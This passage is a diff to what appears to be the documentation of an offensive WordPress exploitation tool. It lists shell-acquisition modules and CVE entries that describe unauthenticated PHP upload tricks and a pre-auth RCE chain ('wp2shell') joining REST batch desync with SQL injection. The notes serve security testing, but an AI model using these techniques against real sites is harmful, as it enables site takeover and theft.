 │  ├─ login.php        # strategi pasca-login: REST media, plugin zip, theme/plugin editor
 │  ├─ acquire.php      # orchestrator acquire_shell()
 │  └─ commands.php     # action CLI: scan/vuln/enum/brute/shell/cmd/exploit/selftest
@@ -757,3 +803,5 @@ Semua function tetap **global** (gak ada namespace/class baru kecuali `Http`); `
 - CVE-2026-131965 — ActivityPub 8.0.0 – 9.4.3: remote media cache gak tervalidasi pas nge-render komentar — unauthenticated arbitrary file upload (CWE-434); fixed 9.4.4 (`OUTPUT_FORMATS` jpg/png + lookup cuma nama format output); PoC wpscan (vizz77, University of Turin; WPVDB `bceac166-f8df-4afb-8ddf-a5e372d51b44`): serve broken-but-valid WebP + PHP di ekor dgn `Content-Disposition: filename=<251 'a'>.php` → rename `.webp` 256 char gagal → `.php` nyangkut di `uploads/activitypub/emoji/<domain>/`; CVSS 9.8 (CISA-ADP), Wordfence 8.1
 - CVE-2026-19513 — Gravity Forms ≤ 3.2.1: form File Upload / multifile unauth nulis file ke `uploads/gravity_forms/<form>-<wp_hash>/` (tmp async / `<y>/<m>` sync) dengan nama asli attacker + isi attacker; fixed 3.2.2 (gate `wp_check_filetype` / validasi chunk untuk tipe file gak didukung; `.php` dkk ditolak kecuali site nambah `upload_mimes`)
 - CVE-2026-125812 — WP Rocket ≤ 3.24.1: AJAX nopriv `rocket_beacon` nyimpen URL `preload_fonts` dari attacker → Host Fonts Locally download CSS + font dari server attacker dan nulis file ngikut path + ekstensi URL apa adanya (`.php`) → unauth RCE; fixed 3.24.2
+- CVE-2026-63030 — WordPress core 6.9.0–6.9.4 / 7.0.0–7.0.1: REST batch route confusion (`POST /batch/v1` nested + primer `///` bikin outer POST `/wp/v2/posts` ke-desync ke handler `/batch/v1` → inner GET `/wp/v2/widgets` / `/wp/v2/users` `author_exclude` ke-desync ke handler posts collection); fixed 6.9.5 / 7.0.2
+- CVE-2026-60137 — WordPress core 6.8.0–6.8.5 / 6.9.0–6.9.4 / 7.0.0–7.0.1: SQL injection `author__not_in` via parameter REST `author_exclude` (skalar masuk mentah); digabung dengan CVE-2026-63030 jadi rantai **wp2shell** pre-auth RCE (UNION 23 kolom `wp_posts` → forged `WP_Post` + object cache poisoning → changeset customizer publish → `parse_request` re-entry admin → `POST /wp/v2/users`); port dari Metasploit `modules/exploits/multi/http/wp_batch_desync_rce.rb`
